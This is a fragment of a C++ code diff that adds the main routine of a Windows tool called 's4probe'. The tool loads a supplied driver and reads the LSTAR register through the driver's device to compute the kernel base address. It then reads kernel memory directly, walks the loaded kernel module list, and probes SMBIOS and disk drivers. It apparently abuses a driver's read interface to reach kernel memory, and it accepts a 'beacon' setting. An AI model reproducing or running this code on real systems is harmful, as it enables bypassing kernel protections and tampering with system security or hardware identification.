+        if (!(v = val(L"--driver=")).empty()) drv = v;
+        else if (!(v = val(L"--beacon=")).empty()) g_beacon.assign(v.begin(), v.end());
+        else if (!(v = val(L"--out=")).empty()) outFile = v;
+        else if (!(v = val(L"--tag=")).empty()) tag = v;
+    }
+    if (!outFile.empty()) g_out = _wfopen(outFile.c_str(), L"wb");
+
+    wchar_t user[256] = L"?"; DWORD usz = 256; GetUserNameW(user, &usz);
+    Log("== s4probe tag=%ls user=%ls ==", tag.c_str(), user);
+    if (!drv.empty() && !LoadDrv(drv)) { Log("driver load failed - abort"); if (g_out) fclose(g_out); return 1; }
+    HANDLE dev = CreateFileW(L"\\\\.\\ETIO", GENERIC_READ | GENERIC_WRITE, FILE_SHARE_READ | FILE_SHARE_WRITE, nullptr, OPEN_EXISTING, 0, nullptr);
+    if (dev == INVALID_HANDLE_VALUE) { Log("open ETIO failed err=%lu", GetLastError()); if (g_out) fclose(g_out); return 1; }
+
+    LoadRamMap();
+    uint64_t lstar = ReadMsr(dev, 0xC0000082);
+    Log("LSTAR=0x%016llX", (unsigned long long)lstar);
+    if (lstar < 0xFFFF800000000000ULL) { Log("LSTAR not canonical - abort"); CloseHandle(dev); if (g_out) fclose(g_out); return 1; }
+
+    uint64_t kbase = lstar - 0x6B8C40ULL; // KiSystemCall64 RVA (ntkrnlmp.pdb 5758092EBD655D3C51206B589E9045AC1)
+    uint8_t hdr[64] = {};
+    bool hok = KRead(dev, kbase, hdr, sizeof(hdr));
+    uint16_t mz = *(uint16_t*)(hdr);
+    uint32_t lfanew = *(uint32_t*)(hdr + 0x3C);
+    Log("NTBASE candidate=0x%016llX kread=%d mz=0x%04X ('%c%c') lfanew=0x%X", (unsigned long long)kbase, hok ? 1 : 0, mz, hdr[0], hdr[1], lfanew);
+    if (!hok || mz != 0x5A4D) { Log("NTBASE: MZ signature mismatch - refusing kernel reads"); CloseHandle(dev); if (g_out) fclose(g_out); return 1; }
+    uint32_t sizeOfImage = 0, ts = 0;
+    if (lfanew && lfanew < 0x1000) {
+        uint8_t nt[0x60] = {};
+        if (KRead(dev, kbase + lfanew, nt, sizeof(nt))) {
+            ts = *(uint32_t*)(nt + 0x08);
+            sizeOfImage = *(uint32_t*)(nt + 0x50);
+            Log("NTBASE PE: sig=0x%08X timestamp=0x%08X SizeOfImage=0x%X", *(uint32_t*)(nt), ts, sizeOfImage);
+        }
+    }
+
+    // module list
+    auto mods = WalkModules(dev, kbase);
+    Log("MODLIST: entries=%u", (unsigned)mods.size());
+    for (auto& m : mods) {
+        std::string nm = W2U(m.name);
+        LogF("MOD %-32s base=0x%016llX size=0x%X", nm.c_str(), (unsigned long long)m.base, m.size);
+    }
+    for (auto& m : mods) {
+        std::string nm = W2U(m.name);
+        std::string low; for (char c : nm) low += (char)tolower((unsigned char)c);
+        if (low == "ntoskrnl.exe" || low == "hal.dll" || low == "disk.sys" || low == "classpnp.sys" || low == "storport.sys" ||
+            low == "dxgkrnl.sys" || low == "dxgmms2.sys" || low == "mssmbios.sys" || low == "partmgr.sys" || low == "stornvme.sys" || low == "storvsc.sys") {
+            Log("MODKEY %s base=0x%016llX size=0x%X", nm.c_str(), (unsigned long long)m.base, m.size);
+        }
+    }
+
+    StepSmbios(dev, kbase);
+    StepDisk(dev);
+
+    Log("== s4probe done ==");
+    CloseHandle(dev);
+    if (g_out) fclose(g_out);
+    return 0;
+}
